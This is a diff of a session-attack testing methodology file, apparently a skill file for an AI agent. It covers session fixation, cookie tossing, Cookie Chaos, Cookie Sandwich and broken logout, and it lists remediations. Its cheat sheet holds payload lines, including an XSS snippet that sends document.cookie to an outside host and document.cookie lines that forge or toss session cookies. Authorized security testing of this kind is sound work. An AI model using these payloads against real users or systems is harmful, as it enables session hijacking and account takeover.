@@ -1,7 +1,7 @@
 ---
 name: godmode-session-attacks
 description: "Session management attacks for authorized web/API testing: session fixation, weak/predictable session-ID entropy and analysis (Burp Sequencer), missing cookie flags (HttpOnly, Secure, SameSite) and the XSS/CSRF impact, session puzzling (variable overloading), broken logout and server-side invalidation, concurrent-session and session-not-rotated-on-privilege-change flaws, token-in-URL leakage, and session hijacking/replay. Covers cookie and token lifecycle mapping, entropy testing, and safe PoC. Overlaps JWT session tokens and CSRF. Load when testing cookies, session IDs, 'remember me' tokens, logout behavior, or any server-managed session state."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: auth
 surface: "Web / API session management"
@@ -34,7 +34,9 @@ cwe:
   - CWE-1004
 owasp:
   - "A07:2021"
+  - "A07:2025"
   - "WSTG-SESS-03"
+  - "WSTG-SESS-02"
 capec:
   - CAPEC-61
 tools:
@@ -69,14 +71,31 @@ sources:
     url: "https://portswigger.net/research/stealing-httponly-cookies-with-the-cookie-sandwich-technique"
     date: "2025"
     kind: research
-  - title: "PortSwigger Research — Cookie Chaos: bypassing __Host and __Secure cookie prefixes"
+  - title: "PortSwigger Research — Cookie Chaos: How to bypass __Host and __Secure cookie prefixes (Zakhar Fedotkin)"
     url: "https://portswigger.net/research/cookie-chaos-how-to-bypass-host-and-secure-cookie-prefixes"
     date: "2025"
     kind: research
+  - title: "PortSwigger bambdas — CookiePrefixBypass custom action (author d0ge)"
+    url: "https://github.com/PortSwigger/bambdas/blob/main/CustomAction/CookiePrefixBypass.bambda"
+    kind: tool
   - title: "Snyk Labs — Hijacking OAuth flows via cookie tossing (GitPod CVE-2024-21583)"
     url: "https://labs.snyk.io/resources/hijacking-oauth-flows-via-cookie-tossing/"
-    date: "2024-11"
+    date: "2024-11-26"
     kind: research
+  - title: "MDN — meta http-equiv: set-cookie is deprecated and ignored by browsers"
+    url: "https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Elements/meta/http-equiv"
+    kind: docs
+  - title: "MDN — Firefox 68 release notes (meta http-equiv set-cookie no longer supported, bug 1457503)"
+    url: "https://developer.mozilla.org/en-US/docs/Mozilla/Firefox/Releases/68"
+    date: "2019-07"
+    kind: docs
+  - title: "MDN — Set-Cookie: cookie prefixes (__Secure-, __Host-, __Host-Http-)"
+    url: "https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie"
+    kind: docs
+  - title: "NVD — CVE-2022-40958 (Firefox: secure-context cookie overwrite via special characters)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2022-40958"
+    date: "2022-09"
+    kind: cve
 ---
 
 # Session Management Attacks — Offensive Testing Methodology
@@ -155,7 +174,9 @@ else no rotation on privilege change / concurrency-> widened fixation window / i
 # Delivery of the fixed ID to the victim:
 #   - URL/param: https://app/?sessionid=KNOWN  (if app reads session from URL)
 #   - Subdomain cookie injection: set Domain=.target.com from a sibling/XSS'd subdomain
-#   - Response splitting / meta-refresh set-cookie
+#   - CRLF / response splitting that injects a Set-Cookie header (godmode-crlf-injection)
+#   - Historical only: <meta http-equiv="Set-Cookie"> via HTML injection. Firefox dropped it in 68
+#     (bug 1457503) and MDN documents that browsers now ignore the pragma; do not report it as a vector.
 # Then: victim logs in using KNOWN id -> attacker reuses KNOWN id -> authenticated as victim.
 ```
 
@@ -222,7 +243,8 @@ The curated techniques above cover the common path; the **full arsenal** — ses
 # fixation deliver:  https://app/?PHPSESSID=KNOWN   |  Set-Cookie: SESSION=KNOWN; Domain=.target.com
 # HttpOnly steal via XSS:  <script>fetch('https://oast/?c='+document.cookie)</script>
 # Cookie Sandwich (HttpOnly, legacy parser):  Cookie: p1="start; sessionId=secret; p2=end"
-# Cookie Chaos / tossing:  Set-Cookie: SESSION=atk; Domain=.target.com   (from weak subdomain)
+# Cookie tossing:  document.cookie="SESSION=atk; Domain=.target.com; Path=/auth/callback"   (from a subdomain)
+# Cookie Chaos:    document.cookie=`${String.fromCodePoint(0x2000)}__Host-SESSION=atk; Domain=.target.com; Path=/`
 # broken logout:  replay the OLD cookie on an authed request AFTER logout -> still 200?
 # puzzling:  walk a partial reset/registration flow that writes session["user"], then hit a page that trusts it
 ```
@@ -232,8 +254,8 @@ The curated techniques above cover the common path; the **full arsenal** — ses
 These are mostly logic/config/parser flaws. High-signal moves (full set, each tied to the control it defeats, in [`bypasses.md`](bypasses.md)):
 
 - **Cookie Sandwich:** defeat `HttpOnly` via legacy RFC2109 parsing + a reflecting endpoint and read channel (`$Version=1` enabler; control cookie order).
-- **Cookie Chaos:** bypass `__Host-`/`__Secure-` prefix guarantees via lenient parsing (CVE-2022-40958-class leading `=`).
-- **Cookie tossing:** overwrite the parent-domain cookie from a weak subdomain (fixation, CSRF-token overwrite, OAuth-flow hijack).
+- **Cookie Chaos:** the browser sees `\u2000__Host-x` (not prefixed) and lets a subdomain set it; a backend that strips Unicode whitespace from names (Django `str.strip()`) reads `__Host-x`, and last-wins replaces the real cookie. Java stacks honouring `$Version=1` may also re-split a cookie into a forged `__Host-` one. Probe with PortSwigger's CookiePrefixBypass bambda.
+- **Cookie tossing:** from a subdomain you control, set your cookie with `Domain=<parent>` and a more specific `Path`; browsers send longer-path cookies first, so the app reads yours on that path only (fixation, CSRF-token overwrite, OAuth account-link hijack). A `__Host-` cookie cannot be tossed this way.
 - **SameSite:** `Lax` still sends on top-level GET navigations; sibling subdomains are same-site.
 - **Fixation precondition:** app reads ID from URL though it ignores the cookie; keeps server state keyed on the old ID after regeneration.
 - **Logout/revocation:** client-only logout, JWT without denylist, un-revoked refresh/remember-me.
@@ -247,8 +269,8 @@ Verify any CVE/version against the vendor advisory before reporting.
 | Date | Technique | Applies to | Notes / Source |
 |---|---|---|---|
 | 2025 | **Cookie Sandwich** — abuse legacy RFC2109 parsing to make a reflecting endpoint echo an `HttpOnly` cookie | apps on legacy cookie parsers (e.g. Tomcat `$Version`) + a reflection/read channel | PortSwigger Research; defeats HttpOnly |
-| 2025 | **Cookie Chaos** — bypass `__Host-`/`__Secure-` prefix guarantees via lenient parsing | apps relying on cookie prefixes | PortSwigger Research; earlier: CVE-2022-40958 (Firefox leading `=`) |
-| 2024-11 | **Cookie tossing -> OAuth/session hijack** — overwrite the parent-domain cookie from a weak subdomain | multi-subdomain apps / OAuth clients | Snyk Labs; GitPod fix used `__Host-` (CVE-2024-21583) |
+| 2025 | **Cookie Chaos** (Zakhar Fedotkin) — forge `__Host-`/`__Secure-` cookies from a subdomain via leading Unicode whitespace that the server trims, or legacy `$Version=1` splitting on Java servers | apps relying on cookie prefixes behind trimming/legacy parsers | PortSwigger Research; CookiePrefixBypass bambda; earlier: CVE-2022-40958 (Firefox < 105) |
+| 2024-11 | **Cookie tossing -> OAuth/session hijack** (#10, PortSwigger top 10 of 2024) — tossed session cookie with a callback-specific `Path` makes the victim's OAuth link land on the attacker's account | multi-subdomain apps / OAuth clients with user-controlled or XSS-able subdomains | Snyk Labs (Elliot Ward, 2024-11-26); GitPod CVE-2024-21583, fixed with `__Host-` |
 | ongoing | **Fixation where ID survives auth** | apps not rotating the session on login | OWASP Session Mgmt Cheat Sheet |
 | ongoing | **JWT "logout" without revocation** | stateless JWT sessions | token valid until exp; needs denylist (-> godmode-jwt) |
 | ongoing | **SameSite default drift** — browsers defaulting Lax, apps relying on it | cross-site POST CSRF where devs assumed protection | OWASP CSRF Prevention Cheat Sheet |
@@ -280,6 +302,7 @@ Framework/appliance session CVEs (predictable IDs, fixation, non-invalidation) r
 - **Real logout:** invalidate server-side state on logout; for JWTs, use short TTLs plus a revocation/denylist and revoke refresh tokens.
 - **Timeouts:** idle and absolute session expiry; cap/annotate concurrent sessions and notify users of new logins.
 - **Scope cookies tightly** so a compromised subdomain can't touch the main session; pair with CSRF tokens regardless of SameSite.
+- **Use `__Host-` session and CSRF cookies** (no `Domain`, `Path=/`) to stop tossing, and make the server reject, not trim, cookie names with leading whitespace or non-token characters; disable legacy RFC 2109 `$Version` handling in the cookie parser.
 - Follow the OWASP Session Management Cheat Sheet.
 
 ## Engagement Cheatsheet
@@ -304,13 +327,17 @@ Framework/appliance session CVEs (predictable IDs, fixation, non-invalidation) r
 
 ## Key References
 
-- CWE-384 (fixation), CWE-613 (insufficient expiration), CWE-331 (insufficient entropy), CWE-1004 (missing HttpOnly); OWASP A07:2021, WSTG-SESS-03; CAPEC-61; ATT&CK T1539, T1550.004.
+- CWE-384 (fixation), CWE-613 (insufficient expiration), CWE-331 (insufficient entropy), CWE-1004 (missing HttpOnly); OWASP A07:2021/A07:2025, WSTG-SESS-03 (fixation), WSTG-SESS-02 (cookie attributes); CAPEC-61; ATT&CK T1539, T1550.004.
 - OWASP Session Management Cheat Sheet — https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html
 - OWASP WSTG — Session Management Testing — https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger — Authentication / session handling — https://portswigger.net/web-security/authentication
 - OWASP CSRF Prevention (SameSite) Cheat Sheet — https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html
 - PortSwigger Research — Cookie sandwich (steal HttpOnly) — https://portswigger.net/research/stealing-httponly-cookies-with-the-cookie-sandwich-technique
-- PortSwigger Research — Cookie Chaos (__Host-/__Secure- bypass) — https://portswigger.net/research/cookie-chaos-how-to-bypass-host-and-secure-cookie-prefixes
-- Snyk Labs — OAuth hijack via cookie tossing — https://labs.snyk.io/resources/hijacking-oauth-flows-via-cookie-tossing/
+- PortSwigger Research — Cookie Chaos (Fedotkin; __Host-/__Secure- bypass) — https://portswigger.net/research/cookie-chaos-how-to-bypass-host-and-secure-cookie-prefixes
+- PortSwigger bambdas — CookiePrefixBypass — https://github.com/PortSwigger/bambdas/blob/main/CustomAction/CookiePrefixBypass.bambda
+- Snyk Labs — OAuth hijack via cookie tossing (2024-11-26) — https://labs.snyk.io/resources/hijacking-oauth-flows-via-cookie-tossing/
+- MDN — meta http-equiv (set-cookie ignored) — https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Elements/meta/http-equiv
+- MDN — Set-Cookie cookie prefixes — https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie
+- NVD — CVE-2022-40958 — https://nvd.nist.gov/vuln/detail/CVE-2022-40958
 - HackTricks — Hacking with cookies — https://book.hacktricks.xyz/pentesting-web/hacking-with-cookies
 - Companion files: [`arsenal.md`](arsenal.md) (full attack set), [`bypasses.md`](bypasses.md) (session defense bypass playbook).
